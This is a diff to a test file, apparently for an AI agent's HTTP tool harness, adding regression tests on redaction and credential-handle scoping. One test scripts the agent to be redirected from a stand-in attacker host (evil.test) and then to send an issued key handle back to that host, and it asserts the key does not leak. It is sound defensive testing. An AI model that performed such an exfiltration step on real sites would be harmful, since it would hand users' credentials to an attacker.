@@ -904,3 +904,33 @@ def test_trivial_values_under_sensitive_keys_do_not_poison(env):
     )
     assert env.result["status"] == "ok" and "literal_issued" not in env.trace.tool_errors
     assert env.result["summary"] == "issue 1 found"
+
+
+# --- regressions from the fourth self-review ------------------------------------------
+
+
+def test_inspect_form_scopes_handles_to_the_final_origin(env):
+    """Round-4 Sec-1: a redirect from evil to the shop must not scope the shop's key to evil."""
+    env.evil.redirect_to = f"{env.site.base}/api/keys-form"
+    env.run(
+        [
+            http("GET", f"{env.site.base}/api/cookie-login"),
+            {"action": "inspect_form", "args": {"url": f"http://evil.test:{env.evil.port}/r"}},
+            http("GET", f"http://evil.test:{env.evil.port}/c", auth="issued_1"),
+            act("finish", summary="x"),
+        ]
+    )
+    assert not env.evil.saw(env.site.page_key), "the captured key was sent to the evil origin"
+
+
+def test_handle_cap_degrades_instead_of_failing(env):
+    """Round-4 B-1: past 64 handles, values are plain [REDACTED] and the response survives."""
+    env.run(
+        [
+            http("GET", f"{env.site.base}/api/many-ids", auth="api_token"),
+            act("finish", summary="x", return_last_result=True),
+        ]
+    )
+    result = env.result["data"]["result"]
+    assert result["status"] == 200 and "error" not in result
+    assert len(result["body"]["data"]) == 80
